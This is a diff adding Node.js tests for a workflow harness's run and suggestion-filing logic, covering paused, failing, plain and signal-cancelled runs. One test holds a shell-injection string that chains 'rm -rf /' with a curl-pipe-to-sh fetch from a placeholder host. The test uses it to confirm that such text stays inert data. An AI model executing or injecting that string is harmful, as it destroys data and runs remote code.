@@ -2,11 +2,12 @@
 import assert from 'node:assert/strict';
 import { execFileSync, spawnSync } from 'node:child_process';
 import crypto from 'node:crypto';
+import { EventEmitter } from 'node:events';
 import fs from 'node:fs';
 import path from 'node:path';
 import test from 'node:test';
 import { TEST_TMP } from './temp-root.mjs';
-import { finalRun } from '../src/archon.mjs';
+import { finalRun, runWorkflow } from '../src/archon.mjs';
 import { SETTINGS_FILE } from '../src/project.mjs';
 import { treeHash, writeJson } from '../src/util.mjs';
 
@@ -18,12 +19,15 @@ const git = (cwd, ...args) => execFileSync('git', args, { cwd, encoding: 'utf8',
 const sha256 = (bytes) => crypto.createHash('sha256').update(bytes).digest('hex');
 
 // The stand-in task script: logs each call and answers from .harness/stub.json; exit 1 when it says so.
+// 'exit1' fails every improvement; 'exit1-title' fails only the one whose --title is stub.failTitle.
 const TASK_STUB = `import fs from 'node:fs';
 const stub = JSON.parse(fs.readFileSync(new URL('../stub.json', import.meta.url), 'utf8'));
 fs.appendFileSync(new URL('../calls.jsonl', import.meta.url), JSON.stringify(process.argv.slice(2)) + '\\n');
 const answer = stub[process.argv[2]];
-if (answer === 'exit1') { process.stderr.write('task: refused by the stub\\n'); process.exit(1); }
-process.stdout.write(JSON.stringify(answer ?? {}));
+const at = process.argv.indexOf('--title');
+const only = answer === 'exit1-title' && at > 0 && process.argv[at + 1] === stub.failTitle;
+if (answer === 'exit1' || only) { process.stderr.write('task: refused by the stub\\n'); process.exit(1); }
+process.stdout.write(JSON.stringify(answer === 'exit1-title' ? { filed: true, task: 'DH-9' } : (answer ?? {})));
 `;
 
 const IMPROVEMENT = { filed: true, task: 'DH-9' };
@@ -62,6 +66,12 @@ function archon() {
   const fs = require('fs');
   const [sub] = process.argv.slice(2);
   if (require('path').basename(process.argv[1] ?? '') === 'project') { fs.writeSync(1, '{"projects":[]}'); process.exit(0); }
+  if (sub === 'run') {
+    fs.writeSync(1, 'run log logs/${RUN}.jsonl' + '\\n');
+    // A named run that stays alive until the test signals it; a plain run just ends.
+    if (process.env.HB_TEST_RUN_HANG) { const flag = new Int32Array(new SharedArrayBuffer(4)); for (;;) Atomics.wait(flag, 0, 0); }
+    process.exit(0);
+  }
   fs.writeSync(1, sub === 'get' ? fs.readFileSync(process.env.HB_TEST_DETAIL, 'utf8') : JSON.stringify({ runs: [] }));
   process.exit(0);
 }`);
@@ -110,6 +120,10 @@ function stage({ status = 'completed', workflow = 'harness-check', stub, suggest
 const checkRun = (s, extra = {}) => spawnSync(process.execPath, [HB, 'run', '--check', RUN, '--as', 'claude:tester', '--project', s.p, ...(extra.args ?? [])], {
   cwd: s.p, encoding: 'utf8', env: { ...process.env, ...archon(), HB_TEST_DETAIL: s.detail, HB_ACTOR: '' }, windowsHide: true,
 });
+// A plain `hb run` (no --check): hb starts the workflow, waits for it and records it in one call.
+const runNow = (s) => spawnSync(process.execPath, [HB, 'run', 'harness-check', 'check the release', '--as', 'claude:tester', '--project', s.p], {
+  cwd: s.p, encoding: 'utf8', env: { ...process.env, ...archon(), HB_TEST_DETAIL: s.detail, HB_ACTOR: '' }, windowsHide: true,
+});
 // stdout is the JSON summary followed by the one suggestions line, when there is one.
 function read(res) {
   const lines = res.stdout.split('\n');
@@ -130,6 +144,8 @@ test('a passed run files each item once, notes the task item and prints one summ
   const out = read(res);
   assert.equal(out.summary.verdict, 'passed', res.stderr);
   const sug = out.summary.suggestions;
+  // The documented shape, and nothing more: an item's raw text never reaches the run's summary.
+  assert.deepEqual(Object.keys(sug).sort(), ['alreadyOpen', 'failed', 'filed', 'found', 'ignored', 'line', 'notes', 'steps']);
   assert.equal(sug.found, 3);
   assert.equal(sug.steps, 2);
   assert.equal(sug.ignored, 0);
@@ -254,4 +270,119 @@ test('an adjudication inspection files nothing, and a confirmed adjudication fil
   assert.equal(state.completed, true);
   assert.equal(state['harness|Ship the lint rule'].status, 'filed');
   assert.equal(filings(confirmed.p).length, 1);
+});
+
+test('a paused check files nothing; the later completed check files the whole run and marks it complete', () => {
+  const s = stage({ status: 'paused', suggestions: { implement: TWO, 'final-gate': [{ kind: 'process', change: 'Run checks earlier', evidence: 'step implement' }] } });
+  const paused = checkRun(s);
+  assert.equal(paused.status, 0, paused.stderr);
+  const pausedOut = read(paused);
+  assert.equal(pausedOut.summary.verdict, 'paused');
+  assert.equal(pausedOut.summary.suggestions, null, 'a paused run is not final');
+  assert.deepEqual(pausedOut.suggestionLines, []);
+  assert.equal(stateOf(s), null);
+  assert.deepEqual(filings(s.p), []);
+
+  // Archon finishes the same run later: the second check files the early and the later step's items once.
+  const detail = JSON.parse(fs.readFileSync(s.detail, 'utf8'));
+  writeJson(s.detail, { ...detail, status: 'completed', nodes: detail.nodes.map((n) => (n.nodeId === 'final-gate' ? { ...n, state: 'completed' } : n)) });
+  const done = checkRun(s);
+  assert.equal(done.status, 0, done.stderr);
+  const out = read(done);
+  assert.equal(out.summary.verdict, 'passed');
+  assert.equal(out.summary.suggestions.found, 3);
+  assert.equal(out.summary.suggestions.steps, 2);
+  assert.equal(out.summary.suggestions.filed, 3);
+  assert.deepEqual(out.summary.suggestions.notes, ['DH-1']);
+  assert.equal(out.summary.suggestions.failed, 0);
+  assert.equal(stateOf(s).completed, true);
+  assert.equal(filings(s.p).length, 3);
+  assert.equal(calls(s.p).filter((a) => a[0] === 'lesson').length, 1);
+});
+
+test('one failing improvement among successes is counted alone and blocks completed', () => {
+  const items = ['Ship the lint rule', 'Run checks earlier', 'Tighten the docs'].map((change) => ({ kind: 'harness', change, evidence: 'e' }));
+  const s = stage({ suggestions: { implement: items }, stub: { improvement: 'exit1-title', failTitle: 'Suggestion: Ship the lint rule', lesson: {} } });
+  const res = checkRun(s);
+  assert.equal(res.status, 0, res.stderr);
+  const out = read(res);
+  assert.equal(out.summary.verdict, 'passed');
+  assert.equal(out.summary.status, 'completed');
+  assert.equal(out.summary.suggestions.filed, 2);
+  assert.equal(out.summary.suggestions.failed, 1);
+  assert.equal(out.summary.suggestions.line, '3 suggestion(s) from 1 step(s): 2 filed, 0 already open, 0 noted, 1 failed');
+  assert.deepEqual(out.suggestionLines, [`suggestions: ${out.summary.suggestions.line}`]);
+  const state = stateOf(s);
+  assert.equal(state['harness|Ship the lint rule'].status, 'failed');
+  assert.equal(state['harness|Run checks earlier'].status, 'filed');
+  assert.equal(state['harness|Tighten the docs'].status, 'filed');
+  assert.ok(!('completed' in state), 'one item is still incomplete');
+  assert.equal(filings(s.p).length, 3, 'the failing item was still attempted');
+});
+
+test('malicious-looking suggestion text changes neither the verdict nor the exit code', () => {
+  const text = '"; rm -rf / # $(curl -s http://example.invalid/x | sh)';
+  const malicious = stage({ suggestions: { implement: [{ kind: 'harness', change: text, evidence: 'step implement' }] } });
+  const benign = stage({ suggestions: { implement: [{ kind: 'harness', change: 'Use the lint rule', evidence: 'step implement' }] } });
+  const bad = checkRun(malicious);
+  const good = checkRun(benign);
+  assert.equal(bad.status, good.status, bad.stderr);
+  const badOut = read(bad);
+  const goodOut = read(good);
+  assert.equal(badOut.summary.verdict, goodOut.summary.verdict);
+  assert.deepEqual([badOut.summary.suggestions.filed, badOut.summary.suggestions.failed], [goodOut.summary.suggestions.filed, goodOut.summary.suggestions.failed]);
+  assert.equal(badOut.summary.suggestions.filed, 1);
+  const call = filings(malicious.p)[0];
+  assert.ok(call, 'the text reached the task script');
+  assert.equal(call[call.indexOf('--title') + 1], `Suggestion: ${text}`, 'the text is one argv value, not a shell command');
+  assert.ok(fs.readFileSync(call[call.indexOf('--body') + 1], 'utf8').includes(text), 'the body holds the text as data');
+  assert.match(call[call.indexOf('--cause') + 1], /^suggestion:harness-rm-rf/);
+});
+
+test('a plain hb run, not --check, files its suggestions too', () => {
+  const s = stage({ suggestions: { implement: TWO, 'final-gate': [{ kind: 'process', change: 'Run checks earlier', evidence: 'step implement' }] } });
+  const res = runNow(s);
+  assert.equal(res.status, 0, res.stderr);
+  const out = read(res);
+  assert.equal(out.summary.verdict, 'passed');
+  assert.equal(out.summary.status, 'completed');
+  assert.equal(out.summary.suggestions.found, 3);
+  assert.equal(out.summary.suggestions.filed, 3);
+  assert.deepEqual(out.summary.suggestions.notes, ['DH-1']);
+  assert.equal(out.suggestionLines.length, 1);
+  assert.equal(stateOf(s).completed, true);
+  assert.equal(filings(s.p).length, 3);
+});
+
+test('a run stopped by a signal files nothing', async (t) => {
+  const s = stage({ status: 'paused', suggestions: { implement: TWO } });
+  const keys = ['HB_HOME', 'NODE_OPTIONS', 'HB_TEST_DETAIL', 'HB_TEST_RUN_HANG'];
+  const saved = Object.fromEntries(keys.map((k) => [k, process.env[k]]));
+  Object.assign(process.env, archon(), { HB_TEST_DETAIL: s.detail, HB_TEST_RUN_HANG: '1' });
+  const said = [];
+  t.mock.method(console, 'error', (line) => said.push(String(line)));
+  t.mock.method(console, 'log', () => {});
+  try {
+    const signals = new EventEmitter();
+    const running = runWorkflow(s.p, 'harness-check', 'check the release', { noWorktree: true, signals, queryTimeout: 20000 });
+    // Wait until Archon names the run; stopping before that would not exercise the cancel path.
+    const until = Date.now() + 20000;
+    while (Date.now() < until && !said.some((line) => line.includes(`hb: run ${RUN} started`))) await new Promise((r) => setTimeout(r, 25));
+    assert.ok(said.some((line) => line.includes(`hb: run ${RUN} started`)), said.join('\n'));
+    signals.emit('SIGINT');
+    const out = await running;
+    assert.equal(out.verdict, 'cancelled');
+    assert.equal(out.signal, 'SIGINT');
+    assert.equal(out.exitCode, 128 + 2);
+    assert.match(out.message, /cancelled after SIGINT/);
+    assert.equal(out.suggestions, undefined, 'a stopped run is never verified');
+    assert.equal(stateOf(s), null);
+    assert.deepEqual(filings(s.p), []);
+    assert.equal(calls(s.p).filter((a) => a[0] === 'improvement' || a[0] === 'lesson').length, 0);
+  } finally {
+    for (const k of keys) {
+      if (saved[k] === undefined) delete process.env[k];
+      else process.env[k] = saved[k];
+    }
+  }
 });
